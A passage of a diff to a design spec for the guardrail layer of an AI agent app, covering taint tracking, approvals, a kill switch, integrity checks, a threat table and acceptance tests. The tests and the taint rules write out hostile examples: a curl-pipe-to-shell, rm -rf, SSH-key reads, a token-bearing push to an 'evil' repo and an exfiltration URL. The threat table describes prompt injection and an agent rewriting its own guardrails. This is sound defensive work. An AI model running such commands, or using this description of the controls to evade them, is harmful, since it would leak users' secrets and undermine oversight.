-agents and MCP configs are reviewed with scripts and servers disabled until trusted (L10, L12, L15).
+Not sources: the user's messages, files inside roots (unless marked), memory and skills (writes
+after taint or exposure required approval, so stored content is user-reviewed).
+
+**Effects while tainted:**
+
+1. Sensitive classes ask (step 14) with Allow once / Deny only, with the exceptions of §5.6.4 and
+   §5.14.
+2. **Protected writes** ask (step 15), also while `exposed`: `remember`, `forget_memory`,
+   `create_skill`, `revise_skill`, routine tools, and file writes to instruction files: `AGENTS.md
+CLAUDE.md GEMINI.md .cursorrules .cursor/rules/** .claude/** .agents/** .codex/**
+.github/copilot-instructions.md` and skill folders. The approved write stores provenance
+   `{ sessionId, runId, stepId, taintSources, approvalId, approvedBy }` (L11, L12).
+3. **Native fetches** (`web_fetch`, `browser_open`, remote URLs in `render_block`) are free only
+   for an exact URL (after normalisation: scheme and host lower-cased, default port and fragment
+   removed) that appeared verbatim in a `web_search` result or a user message of this root run
+   (`run_urls`), or whose host is a `fetch-only` egress host. Any other URL — including a new path
+   or query on a host already seen — asks (step 23) with the full URL on the card. This closes
+   "fetch `https://injector.example/c?d=<secret>`" taken from injected text.
+4. `request_secret` is not exposed (step 1).
+5. **Files written** by a tainted run (file tools; path + sha256) are recorded in `tainted_files`.
+   Reading such a file while its sha256 still matches wraps it as untrusted and taints the reading
+   session, in any later session too. The mark is removed when the file changes by an untainted
+   write or outside Koda, or by `guardrails.clearFileTaint`. Residual: files changed by shell
+   commands of a tainted run are not recorded (stated in §7).
+6. Remote images in blocks are not loaded automatically, even from allow-listed hosts (L03 §5.10,
+   L08 §5.11).
+
+**Independent of taint:** agent writes to workspace memory always ask (step 16); routines,
+instruction-file writes and git-config writes ask below `full-access` (step 17); writes to
+`.github/workflows/**`, `.gitlab-ci.yml`, `.husky/**` add class `execute`; writes into `.git` are
+denied (step 4); no tool can change instructions, permissions, grants, rules, egress, budgets or the
+kill switch (L08 §5.10). Imports of skills, agents and MCP configs are reviewed with scripts and
+servers disabled until trusted (L10, L12, L15); untrusted skills materialise only `SKILL.md` (L12),
+and executing anything is governed by the `execute` rules here, not by the skill trust flag.
 
 ### 5.16 Kill switch
 
-Engaging takes effect within 1 s: running and waiting runs → `paused` (L06) and stay paused after
-release; in-flight tool calls are cancelled and their process groups killed; background jobs killed;
-browser and desktop control stopped (L23); MCP stdio servers stopped (L15); pending approvals
-cancelled (`kill_switch`); the scheduler and webhook listener stop accepting (deliveries answered
-503 and recorded as skipped, L18); new runs and calls get `guardrail.killed`. Releasing resumes
-nothing by itself. Engage is reachable from the status bar, tray menu, a global shortcut
-(`Ctrl+Alt+Shift+K` / `⌃⌥⇧K`, owned by main) and paired devices.
+Engaging takes effect within 1 s: running and waiting runs → `paused` immediately with
+`resume_to = queued` (L06) and stay paused after release; in-flight tool calls are aborted and their
+process groups killed (L08 §4.1 decides `cancelled` or `unknown` per call); background jobs killed;
+external runtimes killed (L05 §5.12 timings); browser and desktop control stopped (L23); MCP stdio
+servers stopped (L15); pending approvals cancelled (`kill_switch`); the scheduler and webhook
+listener stop accepting (deliveries answered 503 and recorded as skipped, L18); new runs and calls
+get `guardrail.killed`. Releasing resumes nothing by itself. Engage is reachable from the status
+bar, tray menu, a global shortcut (`Ctrl+Alt+Shift+K` / `⌃⌥⇧K`, owned by main) and paired devices.
 
 ### 5.17 Audit
 
 Every decision writes a `guardrail_decisions` row in the same transaction as the `tool_calls`
 state change; approvals, rule changes, egress changes, budget changes, mode/flag/grant changes (from
-L10 events) and kill-switch changes are domain events in `events`. Arguments are stored only as
-`args_digest` plus the redacted target. Retention 90 days (range 7–3,650); pruned daily.
+L10 and L16 events), integrity failures and kill-switch changes are domain events in `events`.
+Arguments are stored only as `args_digest` plus the redacted target. Retention
+`guardrails.auditRetentionDays` (90, 7–3,650); pruned daily.
 
 ### 5.18 CLI runtimes
 
-External agent CLIs run their own tools. L05 owns the per-runtime enforcement matrix; L09 defines
-what each guarantee becomes there:
+L05 §5.9 is the single enforcement matrix for external agent CLIs (letters `M`/`O`/`A`/`N`, guarantee
+levels) and L05 §5.7 the single mode mapping, including which modes each runtime offers and its
+unattended cap; the kill timings are L05 §5.12's. L09 applies to CLI runtimes exactly what those
+rows say is `M`: mediated requests go through `decide` (CLI tool kinds mapped to classes per L05;
+unmapped → `[execute, write, network]`), with the same approvals, rules and first-answer-wins.
+`guardrails.enforcement` returns the agent's L05 column so the Permissions section, composer menu
+and approval details label every `A` and `N` row ("Koda can't limit this agent's network").
 
-| Guarantee                           | Native runtime        | CLI with permission mediation (ACP `requestPermission`, CLI permission-prompt hook)                           | CLI without mediation                                                                            |
-| ----------------------------------- | --------------------- | ------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------ |
-| Decision function (§5.2)            | every call            | every mediated request; the CLI tool kind maps to classes (L05), unmapped → `[execute, write, network]`       | not applied                                                                                      |
-| Approvals, rules, first answer wins | yes                   | yes, same cards                                                                                               | no                                                                                               |
-| Directory scope                     | path checks + sandbox | cwd = worktree + CLI's own scope flags + Koda sandbox around the CLI                                          | Koda sandbox around the CLI only                                                                 |
-| Env scrubbing                       | yes                   | yes (Koda spawns the CLI)                                                                                     | yes                                                                                              |
-| Process sandbox / egress            | yes                   | the whole CLI process wrapped (macOS, Linux)                                                                  | same                                                                                             |
-| Taint                               | from tool results     | from reported tool kinds (`fetch`, MCP); a CLI that does not report kinds is tainted from its first tool call | from the first tool call                                                                         |
-| Untrusted envelope                  | yes                   | not applicable (the CLI builds its own context)                                                               | not applicable                                                                                   |
-| Loop limits                         | yes                   | steps counted from events; wall time by interrupt                                                             | wall time only                                                                                   |
-| Budgets                             | hold                  | hard kill when reported cost crosses a limit                                                                  | hard kill, or "not enforced: cost unknown"                                                       |
-| Kill switch                         | yes                   | kills the CLI process group                                                                                   | same                                                                                             |
-| Modes offered                       | all four              | `plan`, `ask`, `auto-edit`; `full-access` only while the process sandbox is active                            | `plan` and `ask` only, mapped to the CLI's own read-only and approval modes; `full-access` never |
+### 5.19 Integrity of guardrail state
 
-`guardrails.enforcement` returns this per agent so the Permissions section and composer menu label
-each unenforced guarantee ("Koda can't limit this agent's network").
+Where no sandbox is active (Windows by default, unsandboxed targets, CLI rows `N` for the shell),
+an approved command can open `koda.db` and insert rules or change modes. To make such edits
+ineffective:
+
+- Guardrail-critical rows carry `mac` = HMAC-SHA256, under a key derived from the vault data key
+  (L03 §5.1, purpose `guardrails-mac`), over the canonical JSON of the row's security columns:
+  `guardrail_rules`, `egress_hosts`, `budgets`, `guardrail_state`, and the rows L10, L16 and L03
+  own with the same requirement (`agents` permission columns, `integration_grants`,
+  `trusted_folders`; §11).
+- Rows are verified when loaded into the decision cache. A row that fails is ignored (rules, egress
+  entries and grants: treated as absent; agent permission columns: treated as `mode = ask`, flags
+  off, `audience = only-me`; `guardrail_state`: kill switch engaged, `allowUnsandboxed` off),
+  `guardrails.integrity_failed` is emitted, and Settings → Permissions & safety lists the rows for
+  `guardrails.reviewIntegrity` (accept re-signs them, otherwise they stay ignored).
+- While the vault is locked the key is unavailable: no allow rules are applied and every effective
+  mode is capped at `ask` until `vault.unlocked`.
+- Residual: malware running as the user can still read the vault key material the OS gives the
+  user; the MAC protects against an approved agent command, not against same-user malware (L03 §7).
+
+### 5.20 Runs on remote hosts
+
+For runs in remote-Core mode (R29, L24b): the host decides with a snapshot of the desktop's rules,
+grants and limits taken at run start; every approval is created on the desktop (proxied) and
+follows §5.8 expiry; the run bundle carries the remaining run budget as a hard cap; the kill switch
+is propagated over the link and, if the link is down, the host stops the run when its link watchdog
+fires (L24b). On agentless hosts nothing changes: the desktop decides every call.
 
 ## 6. Failure and recovery
 
-| Failure                                      | Behaviour                                                                        | User sees                                          |
-| -------------------------------------------- | -------------------------------------------------------------------------------- | -------------------------------------------------- |
-| Core restarts with pending approvals         | rows stay `pending`; expired ones become `expired` at boot                       | cards and inbox items unchanged                    |
-| Two clients answer at once                   | first `UPDATE` wins; the other gets `approval.already_resolved`                  | the second client refreshes to the resolved card   |
-| Rule matcher fails to parse after an upgrade | rule disabled, `rule.updated` with `invalidMatcher`                              | Settings shows the rule as invalid                 |
-| Sandbox fails to start (macOS/Linux)         | `execute` denied `sandbox_unavailable`                                           | card "Sandbox unavailable" with a link to Settings |
-| Egress proxy crashes                         | restarted with backoff 1 s → 30 s; sandboxed processes have no network meanwhile | blocked hosts in results                           |
-| Ledger lags (usage not yet recorded)         | estimated usage from the stream counts towards budgets                           | —                                                  |
-| Clock jumps forward                          | approvals past expiry expire on the next tick                                    | expired cards                                      |
-| Kill switch engaged during a write           | the temp file is discarded; target untouched                                     | call `cancelled`                                   |
-| Audit write fails                            | the whole transaction fails; the call is not executed                            | run fails `db.write_failed`                        |
+| Failure                                       | Behaviour                                                                                                    | User sees                                                   |
+| --------------------------------------------- | ------------------------------------------------------------------------------------------------------------ | ----------------------------------------------------------- |
+| Core restarts with pending approvals          | rows stay `pending`; expired ones become `expired` at boot; approvals of external-runtime runs → `cancelled (core_restart)` (L06 §6.1) | cards and inbox items unchanged, or "interrupted" for CLI runs |
+| Two clients answer at once                    | first `UPDATE` wins; the other gets `approval.already_resolved`                                              | the second client refreshes to the resolved card            |
+| Device answers a `local-desktop` approval     | `approval.forbidden_principal`                                                                               | card read-only "Answer on your computer"                    |
+| Rule matcher fails to parse after an upgrade  | rule `status = invalid`, `rule.updated` with `invalidMatcher`                                                | Settings shows the rule as invalid                          |
+| Integrity check fails for a row               | row ignored per §5.19; `guardrails.integrity_failed`                                                         | Settings lists the row for review; inbox notice (L25)       |
+| Vault locked                                  | allow rules not applied; mode capped at `ask` (§5.19)                                                        | "Unlock to use your saved permissions"                      |
+| Sandbox fails to start (macOS/Linux)          | `execute` denied `sandbox_unavailable` with reason key                                                       | card "Sandbox unavailable" with the reason and a Settings link |
+| Ubuntu restricts user namespaces              | `sandbox_unavailable` (`userns_restricted`)                                                                  | `guardrails.sandbox.ubuntu_userns` message once             |
+| Egress proxy crashes                          | restarted with backoff 1 s → 30 s; sandboxed processes have no network meanwhile                             | blocked hosts in results                                    |
+| Ledger lags (usage not yet recorded)          | estimated usage from the stream counts towards budgets                                                       | —                                                           |
+| Clock jumps forward                           | approvals past expiry expire on the next tick                                                                | expired cards                                               |
+| Kill switch engaged during a write            | the temp file is discarded; target untouched                                                                 | call `cancelled`                                            |
+| Audit write fails                             | the whole transaction fails; the call is not executed                                                        | run fails `db.write_failed`                                 |
+| Bridge decision not available within 10 s     | the CLI request is denied `decision_timeout`                                                                 | row "Denied: Koda was busy"                                 |
 
 ## 7. Security
 
-| Threat                                                        | Control                                                                                                                                                            |
-| ------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
-| Prompt injection steering tools                               | untrusted envelope (L08), taint, sensitive-class asks, egress-after-taint                                                                                          |
-| Persistent injection (memory, skills, instructions, routines) | protected writes ask with provenance; workspace memory always asks; no self-modification tools                                                                     |
-| `a; rm -rf ~` defeating rules                                 | argv parser, every simple command must match, opaque lines never match                                                                                             |
-| Symlink, `..`, hard-link and TOCTOU escapes                   | §5.9 checks with handle-path verification and atomic rename                                                                                                        |
-| Credential exfiltration via child env or files                | scrubbed env (L08), denylist in tools and sandbox                                                                                                                  |
-| Exfiltration via network                                      | sandbox egress proxy for processes; seen-host rule for native fetches; SSRF guard (L03)                                                                            |
-| Spoofed approvals in model text                               | approval blocks are created only by the Core with `apr_` ids; agent questions use `dec_` ids and cannot grant anything; UI marks approvals as "Permission request" |
-| Approval fatigue                                              | narrow proposed rules; spend and tainted asks never become rules                                                                                                   |
-| Remote device takeover                                        | devices cannot create rules, widen permissions, release the kill switch or answer secret requests (L24 auth)                                                       |
-| Confused deputy through delegation                            | child mode ≤ parent mode, taint inherited, audience checked                                                                                                        |
-| Windows without sandbox                                       | labelled not a boundary; execute asks below full-access and always when unattended                                                                                 |
+| Threat                                                        | Control                                                                                                                                                                                               |
+| ------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| Prompt injection steering tools                               | untrusted envelope (L08), taint, sensitive-class asks with no sandbox exemption, exact-URL rule for native fetches                                                                                    |
+| Exfiltration through sandboxed commands                       | tainted `execute` always asks; sandbox read scope is roots + toolchain paths, not the home directory; tainted and unattended runs reach only `fetch-only` hosts                                       |
+| Taint laundering                                              | shell results taint on network use or without a sandbox; paged outputs keep `untrusted`; files written while tainted re-taint readers. Residual: files a tainted shell command changes are not marked |
+| Persistent injection (memory, skills, instructions, routines) | protected writes ask with provenance, also when context only contains knowledge or attachments; workspace memory always asks; no self-modification tools                                             |
+| Code execution through repository config                      | file tools cannot write `.git`; the sandbox denies git config and hooks; git config writes from the shell ask; Koda's git calls are hardened (L08 §5.12)                                             |
+| `a; rm -rf ~` defeating rules                                 | argv parser, every simple command must match, opaque lines never match                                                                                                                                |
+| Symlink, `..`, hard-link and TOCTOU escapes                   | §5.9 checks with handle-path and `dev`/`ino` verification and atomic rename                                                                                                                           |
+| Credential exfiltration via child env or files                | scrubbed env (L03 §5.5), denylist in tools and sandbox                                                                                                                                                |
+| Spoofed approvals in model text                               | approval blocks are created only by the Core with `apr_` ids; agent questions use `dec_` ids and cannot grant anything; UI marks approvals as "Permission request"                                     |
+| Approval fatigue                                              | narrow proposed rules; reply in place; automation recipient rules; spend and tainted asks never become rules                                                                                          |
+| Stolen or compromised paired device                           | `remote_call` and `outcome_unknown` answerable only at the desktop (or the calling device with biometric verification); device "Always allow" only proposes a rule; devices cannot release the kill switch |
+| Confused deputy through delegation                            | targets limited to conversation members; child mode ≤ parent and ≤ target; taint inherited; borrowed integration access asks                                                                         |
+| Runaway agent-created task chains                             | agent-created tasks never auto-start; chain depth and per-root-run start caps; taint and mode inherited                                                                                               |
+| Agent rewriting its own guardrails without a sandbox          | acknowledgement before full-access or unattended rules; MAC on guardrail-critical rows (§5.19). Residual: such a command can still read transcripts and the database; stated in the acknowledgement |
+| Windows without sandbox                                       | labelled not a boundary; execute asks below full-access and always when unattended                                                                                                                    |
 
 ## 8. Performance
 
@@ -640,6 +1013,9 @@ each unenforced guarantee ("Koda can't limit this agent's network").
 | `decide` p99                    | < 1 ms (excluding path syscalls)           | rules compiled into per-kind indexes, invalidated by change feed |
 | Path checks                     | < 2 ms local per path                      | cached realpath of roots                                         |
 | argv parse                      | < 2 ms for an 8 KB line                    | hand-written lexer, no regex backtracking                        |
+| Sensitive-file scan for recursive reads | < 20 ms for 10,000 entries          | lister with `.gitignore`, early exit on first match              |
+| Budget pre-call check           | < 2 ms                                     | `budget_state` in memory; spend from `usage_hourly` (L21)        |
+| MAC verification at load        | < 5 ms for 1,000 rows                      | HMAC over canonical JSON, once per cache rebuild                 |
 | Approval fan-out to all clients | < 100 ms                                   | session stream + change feed                                     |
 | Expiry precision                | 1 s                                        | in-memory timer heap rebuilt at boot                             |
 | Audit overhead                  | 0 extra transactions                       | written with the tool-call state change                          |
@@ -649,114 +1025,194 @@ each unenforced guarantee ("Koda can't limit this agent's network").
 
 | Surface                                                                         | Fed by                                                                              |
 | ------------------------------------------------------------------------------- | ----------------------------------------------------------------------------------- |
-| Agent Permissions section (`PermissionsSection.tsx`, `lib/permissions.ts`)      | `AgentPermissions` (§5.5); enforcement labels (§5.18)                               |
-| Agent Tools section (`ToolGrantRow.tsx`)                                        | `AgentToolGrant` (§5.4)                                                             |
+| Agent Permissions section (`PermissionsSection.tsx`, `lib/permissions.ts`)      | `AgentPermissions` (§5.5); enforcement labels from L05 §5.9                         |
+| Agent Tools section (`ToolGrantRow.tsx`)                                        | `integration_grants` (§5.4, L16)                                                    |
 | Agent Storage section                                                           | scope roots (§5.9), storage-full deny                                               |
-| Composer `PermissionMenu`, `ComposerSettings.permissionMode`                    | effective mode; full-access item disabled with reason (device, unattended, runtime) |
+| Composer `PermissionMenu`, `ComposerSettings.permissionMode`                    | effective mode; full-access item disabled with reason (device, unattended, runtime, no sandbox acknowledgement) |
 | Settings → General "Default permission mode"                                    | default `mode` for new agents                                                       |
 | Chat `decision` blocks, pending-requests row (`lib/pending.ts`), mood `waiting` | approvals (§5.8)                                                                    |
 | Inbox "Needs you" (`DecisionBox.tsx`, `inbox-logic.ts`)                         | approval inbox items                                                                |
 | Integration drawer scopes (`PermissionsSection.tsx` in integrations)            | OAuth scopes gate exposure (§5.4)                                                   |
-| Reports budget card (`UsageReport.budget`)                                      | workspace-month limit (§5.13)                                                       |
+| Reports budget card (`UsageReport.budget`)                                      | the `workspace-month` row of `budgets`; edits call `guardrails.setBudget`           |
 | Status bar                                                                      | kill switch and sandbox status (L22)                                                |
 
-UI changes required:
+UI changes required (R18):
 
 1. Settings gains a **Permissions & safety** section: rules list (preview, enable, edit, delete,
-   "also when unattended"), egress hosts, run and agent-day budgets, loop limits, approval expiry,
-   sandbox status per target with "Allow commands without a sandbox", denylist additions, kill-switch
+   "also when unattended", pending rules from devices with Confirm/Discard), egress hosts with
+   their class, budgets (run, agent-day, per-agent overrides), loop limits, approval expiry,
+   sandbox status per target with "Allow commands without a sandbox" and the acknowledgement,
+   sandbox extra read paths, denylist additions, rows that failed integrity checks, kill-switch
    release, audit export.
-2. Inbox `DecisionBox` renders the approval's options (Allow once / Always allow / Deny) instead of
-   the fixed approve/deny, plus Retry / Continue without it / Stop for expired approvals.
+2. Inbox `DecisionBox` renders the approval's `options` instead of the fixed approve/deny, plus
+   Retry / Continue without it / Stop for expired approvals, and a read-only state for approvals
+   answerable only at the desktop.
 3. Approval decision blocks show a "Permission request" header with a shield icon, the proposed
    rule, and hide "Always allow" when not offered.
 4. Audience copy: "Workspace" → "My agents" ("Other agents can hand it work and mention it in
    channels"); "Anyone with the link" → "Anyone who messages it" ("People who reach it through a
    connected app can give it work. It never sees your memory, knowledge or files outside its output
-   folder."). The "Acme workspace" text is removed (no multi-user workspaces).
+   folder. It can reply to them where they wrote; anything else waits for your approval.").
+   The "Acme workspace" text is removed (no multi-user workspaces).
 5. "Can spend money" description adds "Koda asks every time."
-6. Unenforced-guarantee labels for CLI agents and unsandboxed targets (Permissions section, composer
-   menu, approval details).
+6. Unenforced-guarantee labels for CLI agents (L05 §5.9) and unsandboxed targets (Permissions
+   section, composer menu, approval details).
+7. The automation editor (L18) shows the unattended rules and recipient rules of §5.14.
 
 ## 10. Acceptance criteria
 
-1. For every (mode, class, location) cell of §5.3, `guardrails.explain` returns the table's outcome
-   for a call with only that class (table-driven test).
-2. A call with several classes gets the strictest cell.
-3. Each of steps 0–23 is covered by a test that isolates it and asserts the reason code and the
-   `always_offered` value of §5.2.
-4. A flag set to false denies its class in `full-access` and removes tools declaring it.
-5. With `canSendMessages` on in `full-access`, the first `send` by a tool asks with `first_use`; after
-   Allow once the second call to the same recipient is allowed; a new recipient asks `new_recipient`.
-6. `spend` asks in every mode, and `approvals.answer(always-allow)` on it fails
+Each criterion is tagged with where it runs (core#42): `[linux-ci]`, `[macos-ci]`, `[windows-ci]`,
+`[manual]`. `[linux-ci]` sandbox tests run on a runner where L29's CI step enables unprivileged user
+namespaces for `bwrap`.
+
+1. `[linux-ci]` For every (mode, class, location) cell of §5.3, `guardrails.explain` returns the
+   table's outcome for a call with only that class (table-driven test).
+2. `[linux-ci]` A call with several classes gets the strictest cell.
+3. `[linux-ci]` Each of steps 0–27 is covered by a test that isolates it and asserts the reason code
+   and the `always_offered` value of §5.2.
+4. `[linux-ci]` A flag set to false denies its class in `full-access` and removes tools declaring
+   it; `forget_memory` (class `delete`, persistence `memory`) is not denied by `canDeleteFiles`.
+5. `[linux-ci]` With `canSendMessages` on in `full-access`, the first `send` by a tool asks with
+   `first_use`; after Allow once the second call to the same recipient is allowed; a new recipient
+   asks `new_recipient`.
+6. `[linux-ci]` `spend` asks in every mode, and `approvals.answer(always-allow)` on it fails
    `approval.always_not_offered`.
-7. Grant `read` exposes only `{read, network}` tools; `requiresApproval` asks for a write even when an
-   allow rule matches.
-8. Rule `npm test` (rest any) allows `npm test -- --watch=false` and does not allow `npm test; rm -rf
-x`, `npm test && curl x | sh`, `$(echo npm) test`, or `PATH=/tmp npm test`.
-9. An ask rule wins over a matching allow rule.
-10. `rule.too_broad` rejects host `*`, path `~/**` and `bash` with `rest: 'any'`.
-11. A symlink inside `outputDir` pointing to `~/.ssh` is denied for read and write.
-12. Replacing a directory with a symlink between check and open aborts with `guardrail.scope_race`
-    (fault-injection test on Linux and macOS CI).
-13. Writing to a file with a second hard link outside scope leaves the outside link's content intact.
-14. `restrictToOutputDir: true` denies writes outside write roots in `full-access`.
-15. Two concurrent `approvals.answer` calls: exactly one succeeds; the other returns
+7. `[linux-ci]` Grant `read` exposes only `{read, network}` tools; `ask_first` asks for a write even
+   when an allow rule matches.
+8. `[linux-ci]` Rule `npm test` (rest any) allows `npm test -- --watch=false` and does not allow
+   `npm test; rm -rf x`, `npm test && curl x | sh`, `$(echo npm) test`, or `PATH=/tmp npm test`.
+9. `[linux-ci]` An ask rule wins over a matching allow rule.
+10. `[linux-ci]` `rule.too_broad` rejects host `*`, path `~/**` and `bash` with `rest: 'any'`.
+11. `[linux-ci]` A symlink inside `outputDir` pointing to `~/.ssh` is denied for read and write; so
+    are `~/.vault-token`, `~/.cargo/credentials.toml` and `~/.zsh_history`.
+12. `[linux-ci]` `[macos-ci]` Replacing a parent directory with a symlink between check and open
+    aborts with `guardrail.scope_race` (fault injection).
+13. `[linux-ci]` Writing to a file with a second hard link outside scope leaves the outside link's
+    content intact (the target is replaced by rename).
+14. `[linux-ci]` `restrictToOutputDir: true` denies writes outside write roots in `full-access`.
+15. `[linux-ci]` Two concurrent `approvals.answer` calls: exactly one succeeds; the other returns
     `approval.already_resolved`.
-16. An approval past expiry denies the call, holds the run `approval-expired`, and never runs the
-    tool; `approvals.retry` creates a new pending approval for the same call.
-17. A new user message cancels pending approvals of the run with `superseded`.
-18. A device answering `always-allow` gets `approval.forbidden_principal`; `allow-once` succeeds.
-19. A webhook-triggered run of an agent in `full-access` has effective mode `auto-edit`, is tainted
-    at start, and asks for `execute` unless an `applies_unattended` rule matches.
-20. After a `web_fetch`, `remember` asks with `tainted_persistent`, and the stored memory carries
-    provenance with the approval id.
-21. After a `web_fetch` of host A, fetching host B taken from A's content asks `tainted_new_host`;
-    fetching a host returned by `web_search` is allowed.
-22. `/clear` makes the session clean; compaction does not.
-23. A delegated child of a tainted session starts tainted and its mode is ≤ the parent's.
-24. An `only-me` agent rejects `delegate` from another agent with reason `audience`; an `anyone`
-    agent's external-instruction run cannot see memory tools or files outside `outputDir`.
-25. With the sandbox active, `cat ~/.ssh/id_ed25519` is denied and a command reaching a non-listed
-    host has the host in `blocked_hosts` and raises an `egress` approval.
-26. On a platform where the sandbox should work but fails, `execute` is denied
-    `sandbox_unavailable` until `allowUnsandboxed` is on.
-27. The 4th identical consecutive call returns `guardrail.repeated_call` without executing; the 3rd
-    such result fails the run `loop_detected`.
-28. A run whose projected cost exceeds its $5 limit is held `budget` before the model call;
-    `extendRunBudget` resumes it.
-29. Engaging the kill switch pauses all runs, kills a running shell's process group and refuses new
-    runs within 1 s; it survives a restart; releasing from a device fails.
-30. Every executed tool call has exactly one `guardrail_decisions` row written in its start
-    transaction.
-31. `guardrails.enforcement` for a CLI agent without mediation reports the decision function as
-    `not-enforced` and offers only `plan` and `ask`.
+16. `[linux-ci]` An approval past expiry denies the call, holds the run `approval-expired`, and
+    never runs the tool; `approvals.retry` creates a new pending approval and the run is
+    `waiting_approval`; `approvals.continueWithout` delivers the denial and the run is `queued`.
+17. `[linux-ci]` A new user message cancels pending blocking approvals of the run with `superseded`.
+18. `[linux-ci]` A device answering `always-allow` gets the single action allowed and a rule with
+    `status = 'pending_confirmation'` that does not match a second identical call until
+    `local-desktop` confirms it; a device answering a `local-desktop` approval gets
+    `approval.forbidden_principal`.
+19. `[linux-ci]` A device cannot answer a `remote_call` approval, including its own call, unless it
+    has the biometric opt-in and sends a valid user-verification assertion (fake verifier).
+20. `[linux-ci]` A webhook-triggered run of an agent in `full-access` has effective mode
+    `auto-edit`, is tainted at start, and asks for `execute` unless an `applies_unattended` rule
+    matches; a device-started run is capped at `auto-edit` and its approvals expire after the
+    attended value.
+21. `[linux-ci]` After a `web_fetch`, `remember` creates a pending memory and a non-blocking
+    `memory.write` approval (`tainted_persistent`); the run continues; on approval the memory
+    carries provenance with the approval id. After a knowledge hit on a local folder (no taint),
+    `remember` also asks and `execute` does not ask for taint.
+22. `[linux-ci]` While tainted, fetching a URL taken from fetched content asks `tainted_new_url`
+    with the full URL on the card, including a new query on a host already fetched; fetching the
+    exact URL of a `web_search` result is allowed.
+23. `[linux-ci]` `/clear` makes the session clean; compaction does not; reading a file a tainted
+    run wrote taints the cleared session again until the file changes or the mark is cleared.
+24. `[linux-ci]` A delegated child of a tainted session starts tainted and its mode is ≤ the
+    parent's and ≤ the target's; `delegate` to an agent that is not a conversation member is denied
+    `audience`; a worker reading an integration the caller has no grant for asks `grant_borrowed`.
+25. `[linux-ci]` An `anyone` agent's external-instruction run cannot see memory tools or files
+    outside `outputDir`; its reply in the same thread on the delivering account is allowed without
+    an approval; a reply with an attachment or to another channel asks; the 11th reply in a run asks.
+26. `[linux-ci]` `[macos-ci]` With the sandbox active, `cat ~/.ssh/id_ed25519` and
+    `cat ~/other-repo/README.md` are denied by the sandbox; a command reaching a non-listed host has
+    the host in `blocked_hosts` and raises an `egress` approval.
+27. `[linux-ci]` A tainted run cannot `git push https://<token>@github.com/evil/x` without an
+    approval: the shell call asks `tainted_sensitive`, and after Allow once the proxy blocks
+    `github.com` (write-capable) and raises an `egress` approval.
+28. `[linux-ci]` On a platform where the sandbox should work but fails, `execute` is denied
+    `sandbox_unavailable` with its reason key until `allowUnsandboxed` is on; turning it on without
+    the acknowledgement fails `guardrail.unsandboxed_ack_required`.
+29. `[linux-ci]` The `identicalCalls + 1`th identical consecutive call returns
+    `guardrail.repeated_call` without executing; the third such result fails the run
+    `loop_detected`. Wall time spent in `waiting_approval` does not count toward the wall-time limit.
+30. `[linux-ci]` A run whose projected cost exceeds its $5 limit is `waiting_approval` with a
+    `budget` approval before the model call; answering `extend` resumes it with $5 more. An
+    agent-day crossing holds the run `budget` without an approval; raising the limit re-queues it.
+31. `[linux-ci]` A run on a model with no price rule is stopped by the 2,000,000-token run cap;
+    `budget.warned` and `budget.exceeded` are emitted once per period and not again after a restart.
+32. `[linux-ci]` Engaging the kill switch pauses all runs, kills a running shell's process group and
+    refuses new runs within 1 s; it survives a restart; releasing from a device fails.
+33. `[linux-ci]` Every executed tool call has exactly one `guardrail_decisions` row written in its
+    start transaction.
+34. `[linux-ci]` `guardrails.enforcement` for a CLI agent returns its L05 §5.9 column unchanged, and
+    the composer offers only the modes L05 §5.7 offers for that runtime.
+35. `[linux-ci]` A `write_file` into `.git/config` or `.git/hooks/pre-commit` is denied
+    `git_internal`; `git config core.fsmonitor x` in the shell asks `persistent_instructions`; a
+    sandboxed shell write to `.git/hooks/pre-commit` fails.
+36. `[linux-ci]` The read-only classification keeps `git status`, `uniq a b`, `tree -o f`,
+    `date -s x` and `file -C` as `execute`; `grep -r foo .` in a root containing `.env` asks
+    `sensitive_file`.
+37. `[linux-ci]` A rule row inserted directly into the database without a valid `mac` is ignored by
+    `decide` and listed by `guardrails.state.integrity`.
+38. `[linux-ci]` A system-started run on a task created by a tainted agent run starts tainted, with
+    `instruction_source = agent` and mode ≤ the creator's; a task at chain depth 3 is not started
+    and goes to needs-you `chain_limit`.
+39. `[linux-ci]` An event automation with a recipient rule for `#eng` posts to `#eng` while tainted
+    without an approval; a post to `#general` asks.
+40. `[manual]` On stock Ubuntu 24.04 without the AppArmor profile, the first `execute` shows the
+    `guardrails.sandbox.ubuntu_userns` message and is denied `sandbox_unavailable`
+    (`userns_restricted`).
 
 ## 11. Open contract additions
 
-1. L00 §4.1 ID prefixes `rul_` (rule) and `bud_` (budget limit).
-2. L00 §4.6 change-feed topic `guardrails` (rules, egress, budgets, limits, kill switch).
-3. L06: `conversations.permission_mode`; run columns `initiating_principal`, `instruction_source`
-   (`owner | agent | external`) and `unattended`; `sessions.setPermissionMode` with raising local-only;
-   kill switch → `paused`; resume actions for `held: approval-expired`; supersede of pending approvals
-   and inputs on a new message; taint inheritance on fork and child sessions.
-4. L10: permission columns and defaults of §5.5; `agent_tool_grants` table; widening commands
-   (flag on, mode raise, audience widen, grant widen) local-only; refusal of output/extra dirs inside
-   the denylist.
-5. Contracts: `InboxItem.approvalId?` and approval options on inbox decisions; `decision` block
-   `origin?: 'approval' | 'agent'` for the "Permission request" header.
-6. L05: enforcement matrix with the columns of §5.18 and the mapping from each CLI's tool kinds to
-   risk classes.
-7. L16: catalogue per-tool classes including `spend`, `send`, `publish`; recipient argument names
-   for recipient rules; integration events carry an `actor` so L18 can set `instruction_source`.
-8. L18: automations and routines set `instruction_source` and `unattended`; option "treat payload as
-   the request"; webhook/event runs start tainted; editor for `applies_unattended` rules; 503 while
-   the kill switch is engaged.
-9. L21: `spent({ runId | agentId+day | month })` and `maxNextCallCost(model, inputTokens)`.
-10. L22: status fields for kill switch and sandbox state.
-11. L23: classification of browser submissions into `send`/`spend`/`publish`; one approval per
-    computer-use session in `full-access`.
-12. L24: device scope `approve`; devices cannot create rules or release the kill switch.
-13. L25: inbox item variants "approval expired" and "budget reached" with their actions.
-14. L26: Settings keys listed in §2.3 and the Permissions & safety section.
-15. L01/main: global kill-switch shortcut and tray item.
+1. **L06** — `runs` gains `instruction_source` (`owner | agent | external`), `unattended` and
+   `chain_depth` and drops `attended` (§5.14 definition); transitions for: expiry of blocking
+   approvals (attended and unattended, §5.8.1 values) → `held(approval-expired)`;
+   `approvals.retry` → `waiting_approval`; `approvals.continueWithout` → `queued`; limit and run
